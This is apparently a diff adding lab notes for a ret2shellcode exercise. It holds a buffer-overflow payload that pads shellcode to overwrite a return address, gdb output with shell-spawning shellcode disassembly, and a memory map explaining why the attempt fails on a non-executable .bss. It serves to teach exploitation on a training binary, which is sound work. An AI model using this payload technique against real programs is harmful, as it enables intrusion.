@@ -1,0 +1,47 @@
+[course-style payload: shellcode + padding, return address = buf2 = 0x0804a080]
+payload = shellcode.ljust(112, b"A") + p32(0x0804a080)
+
+$ gdb -q -batch -ex "run < /tmp/r2s/buf2.bin" ...
+[Thread debugging using libthread_db enabled]
+Using host libthread_db library "/lib/x86_64-linux-gnu/libthread_db.so.1".
+No system for you this time !!!
+bye bye ~
+Program received signal SIGSEGV, Segmentation fault.
+0x0804a080 in buf2 ()
+
+[stop]
+eip = 0x804a080
+eip            0x804a080           0x804a080 <buf2>
+esp            0xffffd2d0          0xffffd2d0
+ebp            0x41414141          0x41414141
+=> 0x804a080 <buf2>:	push   $0x68
+   0x804a082 <buf2+2>:	push   $0x732f2f2f
+   0x804a087 <buf2+7>:	push   $0x6e69622f
+   0x804a08c <buf2+12>:	mov    %esp,%ebx
+process 2272
+Mapped address spaces:
+
+	Start Addr   End Addr       Size     Offset  Perms   objfile
+	 0x8048000  0x8049000     0x1000        0x0  r-xp   /mnt/e/projects/BinarySecurityLab/experiments/02_ret2shellcode/ret2shellcode
+	 0x8049000  0x804a000     0x1000        0x0  r--p   /mnt/e/projects/BinarySecurityLab/experiments/02_ret2shellcode/ret2shellcode
+	 0x804a000  0x804b000     0x1000     0x1000  rw-p   /mnt/e/projects/BinarySecurityLab/experiments/02_ret2shellcode/ret2shellcode
+	 0x804b000  0x806d000    0x22000        0x0  rw-p   [heap]
+	0xf7d80000 0xf7da3000    0x23000        0x0  r--p   /usr/lib/i386-linux-gnu/libc.so.6
+	0xf7da3000 0xf7f29000   0x186000    0x23000  r-xp   /usr/lib/i386-linux-gnu/libc.so.6
+	0xf7f29000 0xf7fae000    0x85000   0x1a9000  r--p   /usr/lib/i386-linux-gnu/libc.so.6
+	0xf7fae000 0xf7fb0000     0x2000   0x22e000  r--p   /usr/lib/i386-linux-gnu/libc.so.6
+	0xf7fb0000 0xf7fb1000     0x1000   0x230000  rw-p   /usr/lib/i386-linux-gnu/libc.so.6
+	0xf7fb1000 0xf7fbb000     0xa000        0x0  rw-p   
+	0xf7fc1000 0xf7fc3000     0x2000        0x0  rw-p   
+	0xf7fc3000 0xf7fc7000     0x4000        0x0  r--p   [vvar]
+	0xf7fc7000 0xf7fc9000     0x2000        0x0  r-xp   [vdso]
+	0xf7fc9000 0xf7fca000     0x1000        0x0  r--p   /usr/lib/i386-linux-gnu/ld-linux.so.2
+	0xf7fca000 0xf7fed000    0x23000     0x1000  r-xp   /usr/lib/i386-linux-gnu/ld-linux.so.2
+	0xf7fed000 0xf7ffb000     0xe000    0x24000  r--p   /usr/lib/i386-linux-gnu/ld-linux.so.2
+	0xf7ffb000 0xf7ffd000     0x2000    0x31000  r--p   /usr/lib/i386-linux-gnu/ld-linux.so.2
+	0xf7ffd000 0xf7ffe000     0x1000    0x33000  rw-p   /usr/lib/i386-linux-gnu/ld-linux.so.2
+	0xfffdd000 0xffffe000    0x21000        0x0  rwxp   [stack]
+
+[conclusion]
+.bss (0x0804a000-0x0804b000) is mapped rw-p, so fetching instructions at buf2
+raises SIGSEGV. The stack is mapped rwxp because GNU_STACK is RWE.
